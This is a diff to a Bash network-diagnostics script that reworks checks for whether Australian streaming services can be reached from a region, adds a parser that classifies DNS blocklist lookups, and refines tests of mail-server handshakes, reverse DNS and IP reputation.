+    reg_guard_http "$stack" "$out" && return
+    if [[ "${REG_BODY,,}" == *"video_no_available"* || "$REG_CODE" == "403" || "$REG_CODE" == "451" ]]; then
         write_media_res "$out" "no" "" ""
-    elif [[ "$body" == *"<Mediapolis"* ]]; then
+    elif [[ "$REG_CODE" == "200" && "$REG_BODY" == *"<Mediapolis"* ]]; then
         write_media_res "$out" "yes" "IT" ""
     else
-        write_media_res "$out" "no" "" ""
+        write_media_res "$out" "bad" "" ""
     fi
 }
 
 probe_reg_binge() {
     local stack="$1" out="$2"
-    if [[ "$stack" == "6" && -z "$(resolve_aaaa "startup.core.indazn.com")" ]]; then
+    if [[ "$stack" == "6" && -z "$RAW_PROXY" && -z "$(resolve_aaaa "startup.core.indazn.com")" ]]; then
         write_media_res "$out" "noipv6" "" ""
         return
     fi
-    local resp code="" body allowed cc
-    resp=$(curl_s "$stack" "https://startup.core.indazn.com/v1/main/web?Platform=web&LandingPageKey=generic&Languages=en-AU&Brand=binge" \
-        --http1.1 -sS --max-time 8 -A "$UA_CHROME" \
-        -H "Accept: application/json" -H "Origin: https://binge.com.au" -H "Referer: https://binge.com.au/" \
-        -H "X-BRAND: binge" -H "x-dazn-marco: true" \
-        -w "\n_CODE_:%{http_code}" 2>/dev/null || true)
-    code=$(printf '%s\n' "$resp" | sed -n 's/^_CODE_:\([0-9]*\).*/\1/p' | tail -n 1)
-    body=$(printf '%s' "$resp" | sed '/^_CODE_:/d')
-    if [[ -z "$code" || "$code" == "000" ]]; then
-        [[ "$stack" == "6" ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
-        return
-    fi
-    allowed=$(jq -r 'if .Region.isAllowed == null then "" else (.Region.isAllowed|tostring) end' <<<"$body" 2>/dev/null || true)
-    cc=$(jq -r '.Region.GeolocatedCountry // .Region.Country // empty' <<<"$body" 2>/dev/null | tr '[:lower:]' '[:upper:]')
-    if [[ "$allowed" == "true" ]]; then
-        write_media_res "$out" "yes" "${cc:-AU}" ""
-    elif [[ "$allowed" == "false" || "$code" == "403" || "$code" == "451" || "$body" == *"132986"* ]]; then
+    local REG_CODE="000" REG_URL="" REG_BODY="" REG_RC=0 allowed="" cc=""
+    reg_fetch "$stack" "https://startup.core.indazn.com/v1/main/web?Platform=web&LandingPageKey=generic&Languages=en-AU&Brand=binge" \
+        --http1.1 -H "Accept: application/json" -H "Origin: https://binge.com.au" -H "Referer: https://binge.com.au/" \
+        -H "X-BRAND: binge" -H "x-dazn-marco: true"
+    reg_guard_http "$stack" "$out" && return
+    allowed=$(jq -r 'if .Region.isAllowed == null then "" else (.Region.isAllowed|tostring) end' <<<"$REG_BODY" 2>/dev/null || true)
+    cc=$(jq -r '.Region.GeolocatedCountry // .Region.Country // empty' <<<"$REG_BODY" 2>/dev/null | tr '[:lower:]' '[:upper:]')
+    if [[ "$REG_CODE" == "403" || "$REG_CODE" == "451" || "$allowed" == "false" || "$REG_BODY" == *"132986"* ]]; then
         write_media_res "$out" "no" "" ""
+    elif [[ "$REG_CODE" == "200" && "$allowed" == "true" ]]; then
+        write_media_res "$out" "yes" "${cc:-AU}" ""
     else
         write_media_res "$out" "bad" "" ""
     fi
@@ -11555,63 +16022,63 @@ probe_reg_binge() {
 
 probe_reg_sbs() {
     local stack="$1" out="$2"
-    local body cc
-    body=$(curl_s "$stack" "https://www.sbs.com.au/api/v3/network?context=odwebsite" -sS --max-time 8 -A "$UA_CHROME" 2>/dev/null || true)
-    if [[ -z "$body" ]]; then
-        [[ "$stack" == "6" ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
-        return
-    fi
-    cc=$(jq -r '.get.response.country_code // empty' <<<"$body" 2>/dev/null || true)
+    local REG_CODE="000" REG_URL="" REG_BODY="" REG_RC=0 cc=""
+    reg_fetch "$stack" "https://www.sbs.com.au/api/v3/network?context=odwebsite"
+    reg_guard_http "$stack" "$out" && return
+    [[ "$REG_CODE" == "403" || "$REG_CODE" == "451" ]] && { write_media_res "$out" "no" "" ""; return; }
+    [[ "$REG_CODE" == "200" ]] || { write_media_res "$out" "bad" "" ""; return; }
+    cc=$(jq -r '.get.response.country_code // empty' <<<"$REG_BODY" 2>/dev/null || true)
     if [[ "$cc" == "AU" ]]; then
         write_media_res "$out" "yes" "AU" ""
-    else
+    elif [[ "$cc" =~ ^[A-Z]{2}$ ]]; then
         write_media_res "$out" "no" "" ""
+    else
+        write_media_res "$out" "bad" "" ""
     fi
 }
 
 probe_reg_abciview() {
     local stack="$1" out="$2"
-    local body playable
-    body=$(curl_s "$stack" "https://api.iview.abc.net.au/v2/show/abc-kids-live-stream/video/LS1604H001S00?embed=highlightVideo,selectedSeries" \
-        -sS --max-time 8 -A "$UA_CHROME" 2>/dev/null || true)
-    if [[ -z "$body" ]]; then
-        [[ "$stack" == "6" ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
-        return
-    fi
-    playable=$(jq -r 'if ._embedded.selectedVideo.playable == null then (.playable // "") else ._embedded.selectedVideo.playable end | tostring' <<<"$body" 2>/dev/null || true)
-    if [[ "${body,,}" == *"unavailable outside australia"* || "$playable" == "false" ]]; then
+    local REG_CODE="000" REG_URL="" REG_BODY="" REG_RC=0 playable=""
+    reg_fetch "$stack" "https://api.iview.abc.net.au/v2/show/abc-kids-live-stream/video/LS1604H001S00?embed=highlightVideo,selectedSeries"
+    reg_guard_http "$stack" "$out" && return
+    playable=$(jq -r 'if (._embedded.selectedVideo.playable | type) == "boolean" then (._embedded.selectedVideo.playable | tostring) elif (.playable | type) == "boolean" then (.playable | tostring) else "" end' <<<"$REG_BODY" 2>/dev/null || true)
+    if [[ "${REG_BODY,,}" == *"unavailable outside australia"* || "$playable" == "false" || "$REG_CODE" == "403" || "$REG_CODE" == "451" ]]; then
         write_media_res "$out" "no" "" ""
-    elif [[ "$playable" == "true" ]]; then
+    elif [[ "$REG_CODE" == "200" && "$playable" == "true" ]]; then
         write_media_res "$out" "yes" "AU" ""
     else
-        write_media_res "$out" "no" "" ""
+        write_media_res "$out" "bad" "" ""
     fi
 }
 
 probe_reg_9now() {
     local stack="$1" out="$2"
-    local body
-    body=$(curl_s "$stack" "https://login.nine.com.au" -sSL --max-time 8 -A "$UA_CHROME" 2>/dev/null || true)
-    if [[ -z "$body" ]]; then
-        [[ "$stack" == "6" ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
-    elif [[ "${body,,}" == *"geoblock"* ]]; then
+    if [[ "$stack" == "6" && -z "$RAW_PROXY" && -z "$(resolve_aaaa "www.9now.com.au")" ]]; then
+        write_media_res "$out" "noipv6" "" ""
+        return
+    fi
+    local REG_CODE="000" REG_URL="" REG_BODY="" REG_RC=0
+    reg_fetch "$stack" "https://www.9now.com.au/" -L --compressed
+    reg_guard_http "$stack" "$out" && return
+    reg_url_on_domain "9now\.com\.au" || { write_media_res "$out" "bad" "" ""; return; }
+    if [[ "${REG_URL,,}" == *"geoblock"* || "${REG_BODY,,}" == *"geoblock"* || "${REG_BODY,,}" == *"only available in australia"* || "${REG_BODY,,}" == *"not available in your"* || "$REG_CODE" == "403" || "$REG_CODE" == "451" ]]; then
         write_media_res "$out" "no" "" ""
-    elif [[ "${body,,}" == *"log in to"* ]]; then
+    elif [[ "$REG_CODE" == "200" && "${REG_BODY,,}" == *"9now"* ]] && ! reg_is_generic_html; then
         write_media_res "$out" "yes" "AU" ""
     else
-        write_media_res "$out" "no" "" ""
+        write_media_res "$out" "bad" "" ""
     fi
 }
 
 probe_reg_10play() {
     local stack="$1" out="$2"
-    local body allow
-    body=$(curl_s "$stack" "https://e410fasadvz.global.ssl.fastly.net/geo" -sSL --max-time 8 -A "$UA_CHROME" 2>/dev/null || true)
-    if [[ -z "$body" ]]; then
-        [[ "$stack" == "6" ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
-        return
-    fi
-    allow=$(jq -r 'if .allow == null then "" else (.allow|tostring) end' <<<"$body" 2>/dev/null || true)
+    local REG_CODE="000" REG_URL="" REG_BODY="" REG_RC=0 allow=""
+    reg_fetch "$stack" "https://e410fasadvz.global.ssl.fastly.net/geo" -L
+    reg_guard_http "$stack" "$out" && return
+    [[ "$REG_CODE" == "403" || "$REG_CODE" == "451" ]] && { write_media_res "$out" "no" "" ""; return; }
+    [[ "$REG_CODE" == "200" ]] || { write_media_res "$out" "bad" "" ""; return; }
+    allow=$(jq -r 'if .allow == null then "" else (.allow|tostring) end' <<<"$REG_BODY" 2>/dev/null || true)
     case "$allow" in
         "true")  write_media_res "$out" "yes" "AU" "" ;;
         "false") write_media_res "$out" "no" "" "" ;;
@@ -11625,14 +16092,16 @@ resolve_region_suite() {
     if [[ "$REGION_OPT" != "auto" ]]; then
         case "${REGION_OPT,,}" in
             none|off|skip) echo "NONE" ;;
-            us|na|ca) echo "US" ;;
+            us|na|ca|mx) echo "US" ;;
             jp) echo "JP" ;;
             tw) echo "TW" ;;
             hk|mo) echo "HK" ;;
             sg|sea|my|th|id|vn|ph) echo "SG" ;;
             kr) echo "KR" ;;
             gb|uk) echo "GB" ;;
-            de|fr|eu|nl|it|es|ch|at|se) echo "EU_${cc:-DE}" ;;
+            de|at|ch) echo "EU_DE" ;;
+            fr|be|lu) echo "EU_FR" ;;
+            eu|nl|it|es|pt|se|no|fi|dk|ie|pl|cz|ro|hu|bg|gr|ua) echo "EU_GEN" ;;
             au|nz|oce) echo "AU" ;;
             cn) echo "CN" ;;
             *) echo "US" ;;
@@ -11724,7 +16193,7 @@ run_regional_suite() {
             binge)     echo "startup.core.indazn.com" ;;
             sbs)       echo "www.sbs.com.au" ;;
             abciview)  echo "api.iview.abc.net.au" ;;
-            ninenow)   echo "login.nine.com.au" ;;
+            ninenow)   echo "www.9now.com.au" ;;
             tenplay)   echo "10play.com.au" ;;
             *)         echo "" ;;
         esac
@@ -11742,7 +16211,7 @@ run_regional_suite() {
                 local st reg mth ext
                 IFS='|' read -r st reg mth ext <"$dir/reg_$k"
                 if [[ -z "$mth" && "$st" =~ ^(yes|org|web|app|idc|limited|cn|noprem)$ ]]; then
-                    mth=$(check_dns_unlock_method "$dom")
+                    mth=$(check_dns_unlock_method "$dom" "$stack")
                     write_media_res "$dir/reg_$k" "$st" "$reg" "$mth" "$ext"
                 fi
             fi
@@ -11928,7 +16397,6 @@ DNSBL_SERVERS=(
     "dnsbl.justspam.org"
     "rbl.abuse.ro"
     "bl.mailspike.net"
-    "z.mailspike.net"
     "bl.score.senderscore.com"
     "korea.services.net"
     "rbl.megarbl.net"
@@ -11954,7 +16422,7 @@ DNSBL_SERVERS_V6=(
     "bl.ipv6.spameatingmonkey.net"
     "dnsbl.justspam.org"
     "rbl.abuse.ro"
-    "z.mailspike.net"
+    "bl.mailspike.net"
     "dnsbl.zapbl.net"
 )
 
@@ -11971,14 +16439,153 @@ MAIL_PROVIDERS=(
     "163:163.com:163mx01.mxmail.netease.com"
 )
 
+# Pure RFC 5782 DNSBL dig output classifier (returns: skip| , clean| , marked|<tag> , listed|<tag>)
+# Requires explicit DNS header status NXDOMAIN or NOERROR from `dig +noall +comments +answer`;
+# never misclassifies DNS timeouts, SERVFAIL/REFUSED, open-resolver blocks (127.255.255.*, 127.0.0.255),
+# or captive-DNS non-127.* A records as clean.
+classify_dnsbl_dig_output() {
+    local zone="${1,,}" dig_out="$2"
+    local rcode=""
+    if [[ "$dig_out" =~ status:[[:space:]]*([A-Z0-9]+) ]]; then
+        rcode="${BASH_REMATCH[1]}"
+    fi
+    if [[ "$rcode" != "NXDOMAIN" && "$rcode" != "NOERROR" ]]; then
+        printf 'skip|\n'
+        return 0
+    fi
+    if [[ "$rcode" == "NXDOMAIN" ]]; then
+        printf 'clean|\n'
+        return 0
+    fi
+
+    local -a ips=()
+    local tc_re='flags:[^;]*[[:space:]]tc([[:space:];]|$)'
+    mapfile -t ips < <(printf '%s\n' "$dig_out" | awk 'NF>=3 && $(NF-2)=="IN" && $(NF-1)=="A" && $NF ~ /^[0-9]+\.[0-9]+\.[0-9]+\.[0-9]+$/ {print $NF}')
+    if ((${#ips[@]} == 0)); then
+        if [[ "$dig_out" =~ $tc_re ]]; then
+            printf 'skip|\n'
+        else
+            printf 'clean|\n'
+        fi
+        return 0
+    fi
+
+    local ip_a has_127=0
+    for ip_a in "${ips[@]}"; do
+        if [[ "$ip_a" =~ ^127\.(255\.255\.[0-9]+|0\.[01]\.255)$ ]]; then
+            printf 'skip|\n'
+            return 0
+        fi
+        [[ "$ip_a" == 127.* ]] && has_127=1
+    done
+    if ((has_127 == 0)); then
+        # Non-127.0.0.0/8 answer on DNSBL query indicates captive/hijacked DNS resolver
+        printf 'skip|\n'
+        return 0
+    fi
+
+    if [[ "$zone" == "zen.spamhaus.org" ]]; then
+        local has_sbl=0 has_css=0 has_xbl=0 has_drop=0 has_pbl=0
+        for ip_a in "${ips[@]}"; do
+            case "$ip_a" in
+                127.0.0.2)             has_sbl=1 ;;
+                127.0.0.3)             has_css=1 ;;
+                127.0.0.[4-7])         has_xbl=1 ;;
+                127.0.0.9)             has_drop=1 ;;
+                127.0.0.10|127.0.0.11) has_pbl=1 ;;
+            esac
+        done
+        local -a tags=()
+        ((has_sbl))  && tags+=("SBL")
+        ((has_css))  && tags+=("CSS")
+        ((has_xbl))  && tags+=("XBL")
+        ((has_drop)) && tags+=("DROP")
+        ((has_pbl))  && tags+=("PBL")
+        local tag_str
+        tag_str=$(IFS='+'; echo "${tags[*]}")
+        if ((has_sbl || has_css || has_xbl || has_drop)); then
+            printf 'listed|%s\n' "${tag_str:-ZEN}"
+        elif ((has_pbl)); then
+            printf 'marked|%s\n' "${tag_str:-PBL}"
+        else
+            printf 'skip|\n'
+        fi
+        return 0
+    fi
+
+    local is_listed=0 is_marked=0 is_clean_wl=0
+    for ip_a in "${ips[@]}"; do
+        [[ "$ip_a" == 127.* ]] || continue
+        case "$zone" in
+            bl.mailspike.net|z.mailspike.net)
+                case "$ip_a" in
+                    127.0.0.2|127.0.0.1[0-2]) is_listed=1 ;;
+                    127.0.0.1[3-4])           is_marked=1 ;;
+                    127.0.0.1[5-9]|127.0.0.20) is_clean_wl=1 ;;
+                    *)                        is_marked=1 ;;
+                esac ;;
+            dnsbl.sorbs.net|spam.dnsbl.sorbs.net)
+                if [[ "$ip_a" == "127.0.0.10" ]]; then
+                    is_marked=1
+                elif [[ "$ip_a" =~ ^127\.0\.0\.([2-9]|1[1-9])$ ]]; then
+                    is_listed=1
+                else
+                    is_marked=1
+                fi ;;
+            dnsbl.dronebl.org)
+                if [[ "$ip_a" =~ ^127\.0\.0\.([2-9]|[12][0-9])$ ]]; then
+                    is_listed=1
+                else
+                    is_marked=1
+                fi ;;
+            rbl.efnetrbl.org)
+                if [[ "$ip_a" =~ ^127\.0\.0\.[1-5]$ ]]; then
+                    is_listed=1
+                else
+                    is_marked=1
+                fi ;;
+            tor.dan.me.uk)
+                is_marked=1 ;;
+            black.junkemailfilter.com)
+                case "$ip_a" in
+                    127.0.0.1)     is_clean_wl=1 ;;
+                    127.0.0.2)     is_listed=1 ;;
+                    *)             is_marked=1 ;;
+                esac ;;
+            dnsbl.spfbl.net)
+                case "$ip_a" in
+                    127.0.0.2|127.0.0.3) is_listed=1 ;;
+                    *)                   is_marked=1 ;;
+                esac ;;
+            *)
+                if [[ "$ip_a" =~ ^127\.0\.0\.[2-9]$ ]]; then
+                    is_listed=1
+                else
+                    is_marked=1
+                fi ;;
+        esac
+    done
+
+    if ((is_listed)); then
+        printf 'listed|%s\n' "$zone"
+    elif ((is_marked)); then
+        printf 'marked|%s\n' "$zone"
+    elif ((is_clean_wl)); then
+        printf 'clean|%s\n' "$zone"
+    else
+        printf 'clean|%s\n' "$zone"
+    fi
+}
+
 # Real non-intrusive ESMTP handshake via curl smtp:// (ephemeral source port, respects greet-pause, zero nc needed)
 smtp_handshake() {
     local stack="$1" proto="$2" host="$3" port="$4" ehlo="$5"
-    local out_txt
-    out_txt=$(curl_s "$stack" "${proto}://${host}:${port}/${ehlo}" -v --connect-timeout 4 --max-time 6 -X "NOOP" 2>&1 || true)
+    local out_txt rc=0
+    out_txt=$(curl_s "$stack" "${proto}://${host}:${port}/${ehlo}" -v --connect-timeout 4 --max-time 6 -X "NOOP" 2>&1) || rc=$?
 
-    # Pure Bash /dev/tcp fallback if local curl lacks smtp protocol support (direct mode only)
-    if [[ "$out_txt" == *"Protocol"*"not supported"* && -z "$RAW_PROXY" && "$proto" == "smtp" ]]; then
+    # Pure Bash /dev/tcp fallback if local curl lacks smtp protocol support (direct IPv4 unbound mode only)
+    if [[ "$out_txt" == *"Protocol"*"not supported"* && -z "$RAW_PROXY" && -z "$USE_NIC" && "$stack" == "4" && "$proto" == "smtp" ]]; then
+        rc=0
         out_txt=$(timeout 5 bash -c "
             exec 3<>/dev/tcp/${host}/${port} 2>/dev/null || exit 1
             IFS= read -r -t 3 b <&3 || true
@@ -11989,24 +16596,31 @@ smtp_handshake() {
                 [[ \"\$ln\" =~ ^[245][0-9][0-9][[:space:]] ]] && break
             done
             exec 3>&-
-        " 2>/dev/null || true)
+        " 2>/dev/null) || rc=$?
     fi
 
-    if [[ "$out_txt" =~ \<[[:space:]]250([-[:space:]]) ]]; then
+    if [[ "$out_txt" =~ \<[[:space:]]250([[:space:]]|$) ]]; then
         echo "ok"
-    elif [[ "$out_txt" =~ \<[[:space:]](421|450|451|452|550|553|554)([-[:space:]]) ]]; then
+    elif [[ "$out_txt" =~ \<[[:space:]](421|450|451|452|550|553|554)([-[:space:]]|$) ]]; then
         echo "reject"
-    elif [[ "$out_txt" =~ \<[[:space:]]220([-[:space:]]) ]]; then
-        echo "ok"
-    elif [[ "${out_txt,,}" =~ (socks5|not\ allowed\ by\ ruleset|proxy\ CONNECT\ aborted|received\ HTTP\ code\ 403\ from\ proxy) ]]; then
+    elif [[ "$out_txt" =~ \<[[:space:]]220([-[:space:]]|$) ]]; then
+        echo "banner"
+    elif [[ "${out_txt,,}" != *"socks5 request granted"* ]] && \
+         [[ "${out_txt,,}" =~ (not\ allowed\ by\ ruleset|connection\ not\ allowed|can\'t\ complete\ socks|socks[45].*(rejected|failed|refused)|proxy\ connect\ aborted|received\ http\ code\ [45][0-9][0-9]\ from\ proxy) ]]; then
         echo "proxy_deny"
+    elif ((rc == 6)); then
+        if [[ "$stack" == "6" && -n "$RAW_PROXY" && -n "$(resolve_a "$host")" ]]; then
+            echo "noipv6"
+        else
+            echo "dnserr"
+        fi
     else
         echo "block"
     fi
 }
 
 probe_mail_and_dnsbl() {
-    local stack="$1" ip="$2" ptr="$3" dir="$4"
+    local stack="$1" ip="$2" ptr="$3" dir="$4" ptr_db_ok="${5:-1}"
     if [[ $SKIP_MAIL -eq 1 ]]; then
         echo "skip" >"$dir/mail_local"
         return 0
@@ -12034,15 +16648,44 @@ probe_mail_and_dnsbl() {
             local name dom fb_mx
             IFS=':' read -r name dom fb_mx <<<"$entry"
             (
-                local mx=""
+                local mx="" mx_raw="" mx_dns_ok=0
                 if command -v dig >/dev/null 2>&1; then
-                    mx=$(dig +short +time=2 +tries=1 MX "$dom" 2>/dev/null | sort -n | awk 'NR==1{print $2}')
+                    mx_raw=$(dig +noall +comments +answer +time=2 +tries=1 MX "$dom" 2>/dev/null || true)
+                    [[ "$mx_raw" =~ status:[[:space:]]*(NOERROR|NXDOMAIN) ]] && mx_dns_ok=1
+                    mx=$(printf '%s\n' "$mx_raw" | awk '
+                        NF >= 5 && $(NF-3) == "IN" && $(NF-2) == "MX" && $(NF-1) ~ /^[0-9]+$/ { print $(NF-1), $NF; next }
+                        NF == 2 && $1 ~ /^[0-9]+$/ { print $1, $2 }
+                    ' | sort -n | awk 'NR==1{print $2}')
                     mx="${mx%.}"
+                    [[ "$mx" =~ ^[A-Za-z0-9.-]+\.[A-Za-z]{2,}$ ]] || mx=""
+                    [[ -n "$mx" ]] && mx_dns_ok=1
+                else
+                    mx_dns_ok=1
                 fi
                 [[ -z "$mx" ]] && mx="$fb_mx"
                 local st="block"
                 if [[ -n "$mx" ]]; then
-                    st=$(smtp_handshake "$stack" "smtp" "$mx" "25" "$ehlo_host")
+                    if [[ "$stack" == "6" && -z "$RAW_PROXY" ]]; then
+                        if [[ -n "$(resolve_aaaa "$mx")" ]]; then
+                            st=$(smtp_handshake "$stack" "smtp" "$mx" "25" "$ehlo_host")
+                        elif [[ -n "$(resolve_a "$mx")" ]]; then
+                            st="noipv6"
+                        elif command -v dig >/dev/null 2>&1; then
+                            local aaaa_raw=""
+                            aaaa_raw=$(dig +noall +comments +answer +time=2 +tries=1 AAAA "$mx" 2>/dev/null || true)
+                            if [[ "$aaaa_raw" =~ status:[[:space:]]*(NOERROR|NXDOMAIN) ]]; then
+                                st="noipv6"
+                            else
+                                st="dnserr"
+                            fi
+                        else
+                            st="dnserr"
+                        fi
+                    elif ((mx_dns_ok == 0)) && [[ "$RAW_PROXY" != socks5h://* && -z "$(resolve_a "$mx")" ]]; then
+                        st="dnserr"
+                    else
+                        st=$(smtp_handshake "$stack" "smtp" "$mx" "25" "$ehlo_host")
+                    fi
                 fi
                 echo "$st" >"$dir/smtp_$name"
             ) &
@@ -12051,25 +16694,45 @@ probe_mail_and_dnsbl() {
 
     # 2. Mail rDNS / FCrDNS (Forward-Confirmed reverse DNS) validation
     (
-        if [[ -z "$ptr" ]]; then
-            echo "missing|" >"$dir/mail_fcrdns"
+        local eff_ptr="$ptr" rdns_status_ok=0
+        if [[ -z "$eff_ptr" ]] && command -v dig >/dev/null 2>&1; then
+            local ptr_raw=""
+            ptr_raw=$(dig +noall +comments +answer +time=2 +tries=1 -x "$ip" 2>/dev/null || true)
+            [[ "$ptr_raw" =~ status:[[:space:]]*(NOERROR|NXDOMAIN) ]] && rdns_status_ok=1
+            eff_ptr=$(printf '%s\n' "$ptr_raw" | awk '
+                NF >= 5 && $(NF-2) == "IN" && $(NF-1) == "PTR" { print $NF; exit }
+                NF == 1 && $1 !~ /^;/ && $1 ~ /^[A-Za-z0-9.-]+\.[A-Za-z]{2,}\.?$/ { print $1; exit }
+            ')
+            eff_ptr="${eff_ptr%.}"
+            [[ "$eff_ptr" =~ ^[A-Za-z0-9.-]+\.[A-Za-z]{2,}$ ]] || eff_ptr=""
+        fi
+        if [[ -z "$eff_ptr" ]]; then
+            if ((rdns_status_ok == 1 || ptr_db_ok == 1)); then
+                echo "missing|" >"$dir/mail_fcrdns"
+            else
+                echo "unknown|" >"$dir/mail_fcrdns"
+            fi
         else
-            local clean_ptr="${ptr%.}" fwd_ips="" matched=0 is_dyn=0
+            local clean_ptr="${eff_ptr%.}" fwd_raw="" fwd_ips="" fwd_dns_ok=0 matched=0 is_dyn=0
             if [[ "${clean_ptr,,}" =~ (dynamic|dhcp|pool|broadband|adsl|cable|pppoe|in-addr\.arpa|ip6\.arpa) ]]; then
                 is_dyn=1
             fi
             if command -v dig >/dev/null 2>&1; then
-                if [[ "$stack" == "6" ]]; then
-                    fwd_ips=$(dig +short +time=2 +tries=1 AAAA "$clean_ptr" 2>/dev/null || true)
-                else
-                    fwd_ips=$(dig +short +time=2 +tries=1 A "$clean_ptr" 2>/dev/null || true)
-                fi
+                local q_rr="A"
+                [[ "$stack" == "6" ]] && q_rr="AAAA"
+                fwd_raw=$(dig +noall +comments +answer +time=2 +tries=1 "$q_rr" "$clean_ptr" 2>/dev/null || true)
+                [[ "$fwd_raw" =~ status:[[:space:]]*(NOERROR|NXDOMAIN) ]] && fwd_dns_ok=1
+                fwd_ips=$(printf '%s\n' "$fwd_raw" | awk -v q="$q_rr" '
+                    NF >= 5 && $(NF-2) == "IN" && $(NF-1) == q { print $NF; next }
+                    NF == 1 && $1 !~ /^;/ && ($1 ~ /^[0-9]+\.[0-9]+\.[0-9]+\.[0-9]+$/ || $1 ~ /^[0-9A-Fa-f:]+$/) { print $1 }
+                ')
             elif command -v getent >/dev/null 2>&1; then
                 fwd_ips=$(getent ahosts "$clean_ptr" 2>/dev/null | awk '{print $1}' || true)
+                [[ -n "$fwd_ips" ]] && fwd_dns_ok=1
             fi
             local fip
             for fip in $fwd_ips; do
-                if [[ "${fip,,}" == "${ip,,}" ]]; then
+                if same_canonical_ip "$fip" "$ip"; then
                     matched=1
                     break
                 fi
@@ -12078,6 +16741,8 @@ probe_mail_and_dnsbl() {
                 echo "pass|$clean_ptr" >"$dir/mail_fcrdns"
             elif [[ $matched -eq 1 && $is_dyn -eq 1 ]]; then
                 echo "dyn|$clean_ptr" >"$dir/mail_fcrdns"
+            elif [[ -z "$fwd_ips" && $fwd_dns_ok -eq 0 ]]; then
+                echo "unknown|$clean_ptr" >"$dir/mail_fcrdns"
             elif [[ $is_dyn -eq 1 ]]; then
                 echo "mismatch_dyn|$clean_ptr" >"$dir/mail_fcrdns"
             else
@@ -12088,7 +16753,8 @@ probe_mail_and_dnsbl() {
 
     # 3. External Mail IP Reputation Websites & Authoritative DNSBL (Dual-Stack IPv4 + IPv6)
     local rev_ip=""
-    local -a active_dnsbls=()
+    local -a active_dnsbls=() aux_fam=()
+    ((HAS_V4 == 1)) && [[ -z "$RAW_PROXY" ]] && aux_fam=(-4)
     if [[ "$stack" == "4" ]]; then
         rev_ip=$(awk -F. '{printf "%s.%s.%s.%s", $4, $3, $2, $1}' <<<"$ip")
         active_dnsbls=("${DNSBL_SERVERS[@]}")
@@ -12103,9 +16769,9 @@ probe_mail_and_dnsbl() {
         # 3a. MXToolbox Cloud Blacklist API (~60 mail RBLs; supports IPv4 & IPv6)
         (
             local mxt_tok mxt_html ok_cnt list_cnt list_names
-            mxt_tok=$(curl_aux -4 -fsS --max-time 4 "https://mxtoolbox.com/api/v1/user" -A "$UA_CHROME" | jq -r '.TempAuthKey // empty' 2>/dev/null || true)
+            mxt_tok=$(curl_aux "${aux_fam[@]}" -fsS --max-time 4 "https://mxtoolbox.com/api/v1/user" -A "$UA_CHROME" | jq -r '.TempAuthKey // empty' 2>/dev/null || true)
             if [[ -n "$mxt_tok" ]]; then
-                mxt_html=$(curl_aux -4 -fsS --max-time 7 -G "https://mxtoolbox.com/api/v1/Lookup" \
+                mxt_html=$(curl_aux "${aux_fam[@]}" -fsS --max-time 7 -G "https://mxtoolbox.com/api/v1/Lookup" \
                     --data-urlencode "command=blacklist" \
                     --data-urlencode "argument=${ip}" \
                     --data-urlencode "resultIndex=1" \
@@ -12113,9 +16779,11 @@ probe_mail_and_dnsbl() {
                     --data-urlencode "format=2" \
                     -H "TempAuthorization: $mxt_tok" -A "$UA_CHROME" | jq -r '.HTML_Value // empty' 2>/dev/null || true)
                 if [[ -n "$mxt_html" ]]; then
-                    ok_cnt=$(printf '%s' "$mxt_html" | grep -oE 'alt=.Status Ok.' | wc -l | tr -d ' ')
-                    list_cnt=$(printf '%s' "$mxt_html" | grep -o '&nbsp;LISTED</td>' | wc -l | tr -d ' ')
-                    list_names=$(printf '%s' "$mxt_html" | grep -oE '&nbsp;LISTED</td><td[^>]*><span class="bld_name">[^<]+' | sed -E 's/.*>//' | paste -sd ',' - || true)
+                    local mxt_clean
+                    mxt_clean=$(printf '%s' "$mxt_html" | sed -E 's/NOT([[:space:]]|&nbsp;)+LISTED//gi')
+                    ok_cnt=$(printf '%s' "$mxt_clean" | grep -oE 'alt=.Status Ok.' | wc -l | tr -d ' ')
+                    list_cnt=$(printf '%s' "$mxt_clean" | grep -oE '(&nbsp;|[[:space:]>])LISTED</td>' | wc -l | tr -d ' ')
+                    list_names=$(printf '%s' "$mxt_clean" | grep -oE '(&nbsp;|[[:space:]>])LISTED</td><td[^>]*><span class="bld_name">[^<]+' | sed -E 's/.*>//' | paste -sd ',' - || true)
                     local tot=$((ok_cnt + list_cnt))
                     if ((tot > 0)); then
                         echo "${list_cnt}|${tot}|${list_names}" >"$dir/web_mxtoolbox"
@@ -12126,51 +16794,57 @@ probe_mail_and_dnsbl() {
 
         # 3b. Blocklist.de Abuse/Mail Server Attack API (supports IPv4 & IPv6)
         (
-            local blde att rep
-            blde=$(curl_aux -4 -fsS --max-time 5 -G "https://api.blocklist.de/api.php" --data-urlencode "ip=${ip}")
-            if [[ "$blde" == *"attacks:"* ]]; then
-                att=$(printf '%s' "$blde" | grep -oE 'attacks:[[:space:]]*[0-9]+' | grep -oE '[0-9]+' | head -n 1)
-                rep=$(printf '%s' "$blde" | grep -oE 'reports:[[:space:]]*[0-9]+' | grep -oE '[0-9]+' | head -n 1)
-                echo "${att:-0}|${rep:-0}" >"$dir/web_blocklistde"
+            local blde att="" rep=""
+            blde=$(curl_aux "${aux_fam[@]}" -fsS --max-time 5 -G "https://api.blocklist.de/api.php" --data-urlencode "ip=${ip}")
+            if [[ "$blde" == *"attacks:"* && "$blde" == *"reports:"* ]]; then
+                att=$(printf '%s' "$blde" | grep -oE 'attacks:[[:space:]]*[0-9]+' | grep -oE '[0-9]+' | head -n 1 || true)
+                rep=$(printf '%s' "$blde" | grep -oE 'reports:[[:space:]]*[0-9]+' | grep -oE '[0-9]+' | head -n 1 || true)
+                if [[ "$att" =~ ^[0-9]+$ && "$rep" =~ ^[0-9]+$ ]]; then
+                    echo "${att}|${rep}" >"$dir/web_blocklistde"
+                fi
             fi
         ) &
 
         # 3c. StopForumSpam API (supports IPv4 & IPv6)
         (
             local sfs app freq
-            sfs=$(curl_aux -4 -fsS --max-time 5 -G "https://api.stopforumspam.org/api" --data-urlencode "ip=${ip}" --data-urlencode "json=")
-            if [[ -n "$sfs" && "$sfs" == *'"success":1'* ]]; then
+            sfs=$(curl_aux "${aux_fam[@]}" -fsS --max-time 5 -G "https://api.stopforumspam.org/api" --data-urlencode "ip=${ip}" --data-urlencode "json=")
